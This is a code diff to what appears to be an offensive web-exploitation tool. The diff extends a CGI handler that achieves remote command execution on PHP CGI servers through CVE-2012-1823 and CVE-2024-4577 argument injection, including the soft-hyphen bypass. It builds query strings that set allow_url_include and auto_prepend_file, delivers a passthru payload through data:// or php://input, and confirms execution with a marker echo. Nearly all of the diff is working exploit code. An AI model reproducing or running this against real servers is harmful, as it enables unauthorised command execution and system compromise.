@@ -95,6 +95,11 @@ def run_os_shell(config, http_client, result):
 
 def _resolve_injection(config, finding):
     """Resolve injection parts and index for a finding."""
+    # CGI techniques don't use injection points
+    if finding.technique_type in ('CVE-2012-1823 (PHP CGI)',
+                                  'CVE-2024-4577 (PHP CGI)'):
+        return [''], 0
+
     if finding.param_name.startswith('#') and finding.param_name.endswith('*'):
         parts, _ = config.target.get_injection_points(finding.http_method)
         inject_idx = int(finding.param_name[1:-1]) - 1
@@ -304,9 +309,46 @@ class CgiHandler(BaseRceHandler):
         self.soft_hyphen = (
             'CVE-2024-4577' in self.finding.technique_type)
         self.cgi_path = self.finding.extra.get('cgi_path', '')
-        self.cgi_prefix = self.finding.extra.get('cgi_prefix', '')
+        self._use_input = False
+
+    def setup(self):
+        test_marker = random_string()
+        output = self.execute(f'echo {test_marker}')
+        if output and test_marker in output:
+            return True
+        # data:// failed — try php://input
+        self._use_input = True
+        output = self.execute(f'echo {test_marker}')
+        if output and test_marker in output:
+            self.logger.info(
+                "CGI RCE via php://input", bold=True)
+            return True
+        return False
+
+    def _build_cgi_query(self, value, need_url_include=False):
+        first_d = '%ADd' if self.soft_hyphen else '-d'
+        q = (f'{first_d}+cgi.force_redirect%3d0'
+             f'+-d+cgi.redirect_status_env')
+        if need_url_include:
+            q += '+-d+allow_url_include%3d1'
+        q += f'+-d+auto_prepend_file%3d{value}'
+        return q
 
     def execute(self, cmd):
+        target = self.config.target.parsed_url
+
+        if self.cgi_path:
+            base_url = (f'{target.protocol}://{target.netloc}'
+                        f'{self.cgi_path}')
+        else:
+            base_url = (f'{target.protocol}://{target.netloc}'
+                        f'{target.uri}')
+
+        if self._use_input:
+            return self._execute_input(cmd, base_url)
+        return self._execute_data(cmd, base_url)
+
+    def _execute_data(self, cmd, base_url):
         hex_cmd = cmd.encode().hex()
         php_code = (
             f'<?php echo"{self.prefix_marker}";'
@@ -316,25 +358,38 @@ class CgiHandler(BaseRceHandler):
         safe_b64 = (b64.replace('+', '%2B')
                        .replace('/', '%2F')
                        .replace('=', '%3D'))
-        data_uri = f'data://text/plain%3bbase64,{safe_b64}'
+        value = f'%22data://text/plain%3bbase64,{safe_b64}%22'
 
-        d = '%ADd' if self.soft_hyphen else '-d'
-        if self.cgi_prefix:
-            query = (f'{self.cgi_prefix}+'
-                     f'{d}+auto_prepend_file%3d{data_uri}')
-        else:
-            query = f'{d}+auto_prepend_file%3d{data_uri}'
+        query = self._build_cgi_query(
+            value, need_url_include=True)
+        exploit_url = f'{base_url}?{query}'
 
-        target = self.config.target.parsed_url
-
-        if self.cgi_path:
-            exploit_url = (f'{target.protocol}://{target.netloc}'
-                           f'{self.cgi_path}?{query}')
-        else:
-            exploit_url = (f'{target.protocol}://{target.netloc}'
-                           f'{target.uri}?{query}')
-
+        self.logger.payload(exploit_url)
         resp = self.client.send_request(url_override=exploit_url)
+        if resp == 'Q':
+            return 'Q'
+        if not resp or resp == '':
+            return None
+        return self._extract_output(resp.body)
+
+    def _execute_input(self, cmd, base_url):
+        hex_cmd = cmd.encode().hex()
+        php_code = (
+            f'<?php echo"{self.prefix_marker}";'
+            f'passthru(hex2bin("{hex_cmd}"));'
+            f'echo"{self.suffix_marker}";die();?>')
+
+        query = self._build_cgi_query(
+            'php://input', need_url_include=True)
+        exploit_url = f'{base_url}?{query}'
+
+        self.logger.payload(exploit_url)
+        resp = self.client.send_request(
+            url_override=exploit_url,
+            method_override='POST',
+            post_override=php_code,
+            extra_headers={
+                'Content-Type': 'application/x-www-form-urlencoded'})
         if resp == 'Q':
             return 'Q'
         if not resp or resp == '':
